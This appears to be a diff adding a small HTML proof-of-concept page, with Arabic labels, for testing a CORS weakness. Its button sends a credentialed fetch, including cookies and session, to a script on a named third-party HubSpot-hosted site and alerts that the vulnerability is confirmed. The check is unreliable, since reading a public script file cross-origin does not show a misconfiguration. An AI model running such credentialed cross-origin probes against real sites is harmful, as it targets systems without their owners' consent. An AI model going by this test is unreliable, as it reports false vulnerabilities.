@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS Test PoC</title>
+</head>
+<body>
+    <h2>PoC اختبار ثغرة CORS</h2>
+    <button id="test">إرسال طلب CORS</button>
+
+    <script>
+        document.getElementById('test').onclick = function() {
+            fetch('https://ebunoluwa-oke-49240747.hubspotpagebuilder.com/hs/scriptloader/49240747.js', {
+                method: 'GET',
+                credentials: 'include'  // إرسال الكوكيز والجلسة
+            })
+            .then(response => response.text())
+            .then(data => {
+                console.log('نجح الطلب! محتوى السكريبت:');
+                console.log(data);
+                alert('تم الوصول للسكريبت، الثغرة مؤكدة!');
+            })
+            .catch(err => {
+                console.error('فشل الطلب:', err);
+            });
+        }
+    </script>
+</body>
+</html>
